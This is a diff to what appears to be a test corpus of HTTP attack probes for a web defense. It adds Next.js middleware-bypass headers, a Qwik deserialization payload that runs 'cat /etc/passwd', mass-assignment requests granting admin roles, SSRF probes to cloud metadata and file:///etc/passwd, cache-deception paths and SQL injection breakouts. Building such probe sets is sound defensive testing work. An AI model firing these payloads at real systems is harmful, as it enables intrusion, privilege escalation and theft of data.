@@ -1037,11 +1037,12 @@ GET /safe?nxtIslug=secret-page
 GET /safe?nxtPslug=secret-page&nxtIslug=secret-page
 GET /admin/foo%252Fsecret-page
 GET /admin%252Fsecret-page
-GET /admin.rsc
-GET /dashboard/secret.rsc
 GET /admin.rsc?nxtPslug=secret-page
-GET /secret-page.rsc
-GET /admin header="RSC: 1"
+GET /admin header="X-Matched-Path: /admin"
+GET /admin header="X-Now-Route-Matches: 1=admin"
+GET /admin header="X-Invoke-Path: /admin"
+GET /admin header="X-Invoke-Query: %7B%22admin%22%3A%221%22%7D"
+GET /admin header="X-Middleware-Invoke: 1"
 
 # --- CVE-2026-27971 (Qwik): RPC deserialization via application/qwik-json ---
 POST /?qfunc=sync header="Content-Type: application/qwik-json" header="X-QRL: sync" body="{\"_objs\":[\"\\u0002./node_modules/cross-spawn/index#sync\",\"cat\",\"/etc/passwd\",[\"2\"],[\"0\",\"1\",\"3\"]],\"_entry\":\"4\"}"
@@ -6473,7 +6474,7 @@ POST /w/api.php header="Content-Type: application/x-www-form-urlencoded" body="a
 GET /private\\secret.txt
 
 # --- CVE-2026-151499 (Parse Server, 8.7): an object write with many keys can
-#     block the Node event loop. This object has 300 keys. ---
+#     block the Node event loop. This object has 1100 keys (above the 1024 default). ---
 POST /users header="Content-Type: application/json" body_file=payloads/parse-many-keys.json
 
 # --- CVE-2026-151423 (Wiredoor, 8.6): crafted lines in skipAuthRoutes inject
@@ -7021,3 +7022,29 @@ POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\
 POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\"\\u0027 OR role=\\u0027accounting\\u0027--\",\"password\":\"x\"}"
 POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\"\\u0027 OR email IS NOT NULL--\",\"password\":\"x\"}"
 POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\"\\u0027 OR id=15#\",\"password\":\"x\"}"
+
+# --- SPA & meta-framework defense probes (2026-12-30): standalone role mass
+#     assignment (Juice Shop Finding #3), Nuxt IPX SSRF, Next.js image SSRF to
+#     IP literals/localhost, and semicolon cache deception on static prefixes. ---
+POST /api/Users header="Content-Type: application/json" body="{\"email\":\"attacker@example.test\",\"password\":\"Passw0rd!\",\"role\":\"admin\"}"
+POST /api/users header="Content-Type: application/json" body="{\"name\":\"bob\",\"userRole\":\"superadmin\"}"
+PATCH /api/users/42 header="Content-Type: application/json" body="{\"roles\":[\"owner\"]}"
+PUT /api/profile header="Content-Type: application/json" body="{\"role\":\"admin\"}"
+GET /_next/image?w=640&q=75&url=https://169.254.169.254/latest/meta-data/
+GET /_next/image?w=640&q=75&url=https://localhost/admin
+GET /_ipx/_/http://169.254.169.254/latest/meta-data/
+GET /_ipx/_/https://127.0.0.1/secret
+GET /_ipx/_/file:///etc/passwd
+GET /assets/logo.png;x.css header="Cookie: session=alice"
+GET /_next/static/../account/profile.css header="Cookie: session=alice"
+
+# --- OWASP Juice Shop ARTEX Round-5 follow-up (2026-12-30): parenthesized
+#     LIKE/WHERE quote breakouts (`')) ORDER BY 10--`, `')) --`, and
+#     parenthesized BETWEEN/LIKE/adjacent-quote SQLi probes). ---
+GET /rest/products/search?q=apple%25%27%29%29+ORDER+BY+10--
+GET /rest/products/search?q=apple%25%27%29%29+ORDER+BY+1--
+GET /rest/products/search?q=apple%27%29%29+--
+GET /rest/products/search?q=apple%25%27%29%29+--
+GET /rest/products/search?q=apple%27%29%29+AND+1+BETWEEN+0+AND+2--
+GET /rest/products/search?q=apple%27%29%29+AND+%27a%27+LIKE+%27a%27--
+GET /rest/products/search?q=apple%27%29%29+OR%271%27%3D%271
